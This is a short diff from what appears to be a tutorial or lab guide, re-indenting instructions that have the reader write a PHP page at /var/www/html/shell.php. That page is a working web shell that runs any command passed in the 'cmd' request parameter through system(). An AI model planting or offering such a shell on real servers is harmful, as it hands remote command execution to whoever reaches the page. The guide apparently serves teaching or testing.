@@ -14,9 +14,9 @@
  - Start by editing this file: `nano /var/www/html/shell.php`
 - Write in this simple page:
 
-	<?php
-	if(isset($_REQUEST['cmd'])){
+		<?php
+		if(isset($_REQUEST['cmd'])){
 		$cmd = ($_REQUEST['cmd']);
 		system($cmd);
-	}
-	?>
+		}
+		?>
